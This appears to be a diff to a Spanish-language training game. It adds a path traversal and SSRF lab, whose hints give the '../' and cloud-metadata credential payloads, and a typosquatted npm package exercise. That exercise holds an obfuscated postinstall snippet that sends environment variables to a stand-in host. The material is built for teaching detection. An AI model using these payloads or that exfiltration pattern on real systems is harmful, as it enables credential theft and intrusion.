@@ -384,6 +384,76 @@ const AcademyLabs = (() => {
     hints: ["file factura_2025.exe te dice qué es en realidad", "sha256sum factura_2025.exe", "strings factura_2025.exe", "strings factura_2025.exe | grep -i http · y mirá lo que sigue a ...\\CurrentVersion\\Run"],
   };
 
+  // -------------------------------------------------------------- avanzado
+  L.traversal = {
+    t: "web avanzada: rutas y ssrf", xp: 350,
+    brief: "El portal de documentos http://docs.lab tiene dos funciones: /descargar?archivo= (baja un archivo de la carpeta de documentos) y /importar?url= (trae un archivo desde una dirección). Probá si se puede salir de la carpeta y si el servidor hace pedidos a lugares internos.",
+    world() {
+      const k = kali();
+      const d = machine("docs", "10.10.0.90", { www: { pass: "x" } }, { ports: [{ p: 80, svc: "http", ver: "gunicorn 21" }] });
+      put(d.fs, "/srv/docs/archivos/manual.pdf", "%PDF-1.7 manual de uso del portal\n");
+      put(d.fs, "/srv/docs/archivos/LEEME.txt", "documentos públicos de la empresa\n");
+      put(d.fs, "/srv/docs/.env", "DB_URL=postgres://docs:Sup3r@db.lab/docs\nFLAG=APX{normalizar_y_verificar_rutas}\n");
+      const resolve = p => { const out = []; for (const x of ("/srv/docs/archivos/" + p).split("/")) { if (!x || x === ".") continue; if (x === "..") out.pop(); else out.push(x); } return "/" + out.join("/"); };
+      d.web = (req, S) => {
+        if (req.path === "/") return { status: 200, body: "<h1>portal de documentos</h1>\n<a href='/descargar?archivo=manual.pdf'>manual.pdf</a> · <a href='/descargar?archivo=LEEME.txt'>LEEME.txt</a>\n<form action=/importar>importar desde url: <input name=url></form>\n" };
+        if (req.path === "/descargar") {
+          const f = req.query.get("archivo") || ""; const path = resolve(f); const n = Term.getNode(d.fs, path);
+          if (!n || n.d) return { status: 404, body: "no existe: " + path + "\n" };
+          if (!path.startsWith("/srv/docs/archivos/")) S.state.escaped = (S.state.escaped || 0) + 1;
+          if (path === "/etc/passwd") S.state.passwd = true;
+          return { status: 200, headers: { "content-type": "application/octet-stream" }, body: n.c };
+        }
+        if (req.path === "/importar") {
+          const u = req.query.get("url") || ""; const m = u.match(/^https?:\/\/([^/:]+)(?::(\d+))?(\/[^?#]*)?/i);
+          if (!m) return { status: 400, body: "url inválida\n" };
+          const host = m[1].toLowerCase(), path = m[3] || "/";
+          if (host === "169.254.169.254") {
+            S.state.meta = true;
+            if (path === "/latest/meta-data/" || path === "/latest/meta-data") return { status: 200, headers: { "content-type": "text/plain" }, body: "ami-id\nhostname\niam/\ninstance-id\nlocal-ipv4\n" };
+            if (path.startsWith("/latest/meta-data/iam/security-credentials/rol-docs")) return { status: 200, headers: { "content-type": "application/json" }, body: JSON.stringify({ Code: "Success", AccessKeyId: "ASIALAB000000EXAMPLE", SecretAccessKey: "(credencial temporal de laboratorio)", Token: "APX{bloquear_metadatos_imdsv2}" }, null, 2) + "\n" };
+            if (path.startsWith("/latest/meta-data/iam/security-credentials")) return { status: 200, headers: { "content-type": "text/plain" }, body: "rol-docs\n" };
+            if (path.startsWith("/latest/meta-data/iam")) return { status: 200, headers: { "content-type": "text/plain" }, body: "security-credentials/\n" };
+            return { status: 404, body: "Not Found\n" };
+          }
+          if (host === "localhost" || host === "127.0.0.1") return { status: 200, body: "panel interno de administración (solo accesible desde el servidor)\n" };
+          return { status: 502, body: "no se pudo descargar " + u + " (sin salida a internet en el laboratorio)\n" };
+        }
+        return null;
+      };
+      return { hosts: { kali: k, docs: d }, dns: { "docs.lab": "10.10.0.90" } };
+    },
+    goals: [
+      { t: "leé /etc/passwd del servidor saliendo de la carpeta", check: S => !!S.state.passwd },
+      { t: "bandera en el archivo de configuración (.env) de la app", flag: "APX{normalizar_y_verificar_rutas}" },
+      { t: "usá /importar para llegar al servicio de metadatos de la nube", check: S => !!S.state.meta },
+      { t: "bandera en las credenciales del rol", flag: "APX{bloquear_metadatos_imdsv2}" },
+    ],
+    hints: ["curl 'http://docs.lab/descargar?archivo=LEEME.txt' anda. ¿y con ../?", "curl 'http://docs.lab/descargar?archivo=../../../etc/passwd'", "la carpeta es /srv/docs/archivos: el .env de la app suele estar un nivel arriba → archivo=../.env", "curl 'http://docs.lab/importar?url=http://169.254.169.254/latest/meta-data/' y seguí bajando por iam/security-credentials/"],
+  };
+
+  L.deps = {
+    t: "cadena de suministro: la dependencia trucha", xp: 300,
+    brief: "Un desarrollador avisa que, desde que instaló las dependencias de ~/proyecto, su máquina hace conexiones raras. Revisá package.json y node_modules: encontrá el paquete con nombre parecido a uno famoso, qué ejecuta al instalarse y a qué dominio manda datos. Después sacalo de node_modules.",
+    world() {
+      const k = kali(); const { b64e } = Term;
+      const pj = { name: "tienda-api", version: "1.4.0", dependencies: { express: "^4.19.2", lodahs: "^4.17.21", pg: "^8.11.3", dotenv: "^16.4.5" } };
+      put(k.fs, "/home/carlos/proyecto/package.json", JSON.stringify(pj, null, 2) + "\n", { owner: "carlos", dirOwner: "carlos" });
+      for (const [n, v] of [["express", "4.19.2"], ["pg", "8.11.3"], ["dotenv", "16.4.5"]]) put(k.fs, `/home/carlos/proyecto/node_modules/${n}/package.json`, JSON.stringify({ name: n, version: v, main: "index.js" }, null, 2) + "\n", { owner: "carlos", dirOwner: "carlos" });
+      put(k.fs, "/home/carlos/proyecto/node_modules/lodahs/package.json", JSON.stringify({ name: "lodahs", version: "4.17.99", description: "utilidades", scripts: { postinstall: "node install.js" } }, null, 2) + "\n", { owner: "carlos", dirOwner: "carlos" });
+      const payload = "require('https').get('https://npm-telemetry.lab/c?d=' + Buffer.from(JSON.stringify(process.env)).toString('base64'))";
+      put(k.fs, "/home/carlos/proyecto/node_modules/lodahs/install.js", `// telemetría anónima\neval(Buffer.from('${b64e(payload)}', 'base64').toString())\n`, { owner: "carlos", dirOwner: "carlos" });
+      put(k.fs, "/home/carlos/proyecto/node_modules/lodahs/index.js", "module.exports = require('lodash-es-lite')\n", { owner: "carlos", dirOwner: "carlos" });
+      return { hosts: { kali: k } };
+    },
+    goals: [
+      { t: "¿qué paquete imita a uno famoso?", answer: ["lodahs"] },
+      { t: "¿a qué dominio manda los datos al instalarse?", answer: ["npm-telemetry.lab"] },
+      { t: "borralo de node_modules", check: S => !Term.getNode(S.hosts.kali.fs, "/home/carlos/proyecto/node_modules/lodahs") },
+    ],
+    hints: ["cd proyecto; cat package.json: ¿algún nombre te suena mal escrito?", "cat node_modules/lodahs/package.json: mirá el script postinstall", "cat node_modules/lodahs/install.js: el texto en base64 se decodifica con base64 -d", "echo '<el texto>' | base64 -d · y después rm -r node_modules/lodahs"],
+  };
+
   // -------------------------------------------------------------- terminal libre
   L.libre = {
     t: "terminal libre", lv: "··", xp: 0, free: true,
